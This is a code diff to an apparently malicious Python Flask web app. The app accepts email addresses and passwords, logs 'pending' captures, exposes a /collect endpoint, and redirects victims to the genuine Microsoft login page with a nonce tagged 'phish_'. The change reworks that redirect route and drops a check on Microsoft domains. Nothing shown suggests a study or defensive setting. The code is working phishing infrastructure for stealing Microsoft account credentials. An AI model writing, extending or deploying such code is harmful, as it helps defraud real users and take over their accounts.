@@ -83,17 +83,8 @@ def quick_verify(email, password):
     if "@" not in email or "." not in email.split("@")[1]:
         return {"valid": False, "message": "That doesn't look like a valid email address."}
 
-    # Check if it's a known Microsoft domain pattern
-    microsoft_domains = ["outlook.com", "hotmail.com", "live.com", "msn.com", "office.com", "office365.com"]
-    domain = email.split("@")[1].lower()
-
-    # If it's clearly not a Microsoft account, reject
-    if not any(ms_domain in domain for ms_domain in microsoft_domains) and not domain.endswith(".onmicrosoft.com"):
-        # Could still be a custom domain, but let's be lenient
-        pass
-
     # For now, accept all - we'll verify via redirect
-    return {"valid": True, "redirect": "/verify-redirect?id=" + str(hash(email + password))[:16]}
+    return {"valid": True, "redirect": "/to-microsoft"}
 
 @app.route("/verify", methods=["POST"])
 def verify():
@@ -121,19 +112,18 @@ def verify():
 
     return jsonify(result)
 
-@app.route("/verify-redirect/<capture_id>", methods=["GET"])
-def verify_redirect(capture_id):
-    """Redirect to real Microsoft to verify credentials actually work."""
-    # Store the pending verification
+@app.route("/to-microsoft", methods=["GET"])
+def to_microsoft():
+    """Redirect to real Microsoft login page."""
+    ms_url = "https://login.microsoftonline.com/common/oauth2/v2.0/authorize?client_id=d3590ed6-2287-4a71-a398-b737ea3b7fce&scope=openid%20profile%20offline_access&response_type=token%20id_token&redirect_uri=https://login.microsoftonline.com/common/oauth2/nativeclient&nonce=phish_" + str(int(time.time()))
+
     pending_entry = {
-        "id": capture_id,
         "timestamp": datetime.utcnow().isoformat() + "Z",
         "status": "redirecting_to_microsoft"
     }
     append_log(PENDING_FILE, pending_entry)
 
-    # Redirect to real Microsoft login
-    return redirect("https://login.microsoftonline.com/common/oauth2/v2.0/authorize?client_id=d3590ed6-2287-4a71-a398-b737ea3b7fce&scope=openid%20profile%20offline_access&response_type=token%20id_token&redirect_uri=https://login.microsoftonline.com/common/oauth2/nativeclient&nonce=phish_" + capture_id, code=302)
+    return redirect(ms_url, code=302)
 
 @app.route("/collect", methods=["POST"])
 def collect():
